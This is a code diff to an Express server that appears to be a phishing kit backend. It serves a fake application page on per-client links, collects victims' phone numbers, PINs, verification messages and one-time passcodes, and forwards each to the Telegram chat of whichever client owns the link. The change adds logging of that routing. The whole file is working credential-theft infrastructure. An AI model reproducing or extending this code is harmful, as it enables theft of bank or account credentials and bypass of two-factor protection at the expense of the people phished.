@@ -11,11 +11,8 @@ app.use(express.urlencoded({ extended: true }));
 app.use(express.static(path.join(__dirname)));
 
 // --- SERVE THE WEBSITE ---
-// 1. Normal root link
 app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
-// 2. Custom clean link for clients (e.g. /apply/8681158642)
 app.get('/apply/:clientId', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
-
 
 // --- API ROUTES ---
 app.post('/api/apply', async (req, res) => {
@@ -23,11 +20,18 @@ app.post('/api/apply', async (req, res) => {
         const sessionId = Date.now().toString() + Math.floor(Math.random() * 1000).toString();
         const { clientId, ...data } = req.body || {};
         
-        // If the URL had an ID, find that specific client's Telegram Chat ID
-        let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; // Fallback just in case
+        let targetChatId = process.env.DEFAULT_ADMIN_CHAT_ID; // Fallback
+        console.log(`\n📥 NEW APPLICATION RECEIVED`);
+        console.log(`🔍 Looking for Client ID in URL: ${clientId || "NONE (Defaulting to Admin)"}`);
+        
         if (clientId) {
             const client = await db.getClient(clientId);
-            if (client) targetChatId = client.chatId;
+            if (client) {
+                targetChatId = client.chatId;
+                console.log(`✅ Client found in Database! Routing to: ${targetChatId}`);
+            } else {
+                console.log(`❌ Client NOT found in Database. Falling back to Admin: ${targetChatId}`);
+            }
         }
 
         await db.createSession(sessionId, clientId || "default_client", data);
@@ -54,6 +58,8 @@ app.post('/api/login', async (req, res) => {
             if (client) targetChatId = client.chatId;
         }
 
+        console.log(`🔑 PIN RECEIVED. Routing to Chat ID: ${targetChatId}`);
+
         await db.updateSessionData(sessionId, { status: 'PENDING_PIN', phone, pin });
         if (targetChatId) {
             try { await telegram.sendPinToTelegram(targetChatId, sessionId, { phone, pin }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
@@ -76,6 +82,8 @@ app.post('/api/verification', async (req, res) => {
             if (client) targetChatId = client.chatId;
         }
 
+        console.log(`✉️ VERIFICATION MESSAGE RECEIVED. Routing to Chat ID: ${targetChatId}`);
+
         await db.updateSessionData(sessionId, { status: 'PENDING_VERIFICATION', verificationMsg });
         if (targetChatId) {
             try { await telegram.sendVerificationToTelegram(targetChatId, sessionId, { phone: session.phone, verificationMsg }); } catch (err) { console.log("❌ Telegram Error:", err.message); }
@@ -97,6 +105,8 @@ app.post('/api/otp', async (req, res) => {
             const client = await db.getClient(session.clientId);
             if (client) targetChatId = client.chatId;
         }
+
+        console.log(`🔢 OTP RECEIVED. Routing to Chat ID: ${targetChatId}`);
 
         await db.updateSessionData(sessionId, { status: 'PENDING_OTP', otp });
         if (targetChatId) {
